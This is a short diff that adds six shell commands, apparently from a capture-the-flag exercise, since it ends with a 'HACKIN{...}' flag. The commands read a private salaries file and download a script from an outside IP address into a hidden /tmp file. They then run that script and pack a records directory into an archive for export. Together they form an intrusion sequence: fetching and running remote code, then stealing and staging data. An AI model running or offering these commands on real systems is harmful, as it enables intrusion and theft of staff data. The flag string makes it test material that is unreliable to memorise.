@@ -1,0 +1,6 @@
+ls -la /srv/office/private
+cat /srv/office/private/salaries.txt
+wget http://203.0.113.9/tools/x.sh -O /tmp/.x.sh
+sh /tmp/.x.sh
+tar -czf /tmp/export.tgz /srv/office/records
+# session note evidence=HACKIN{57f39d3e0396ded0d5be550ce77391e9}
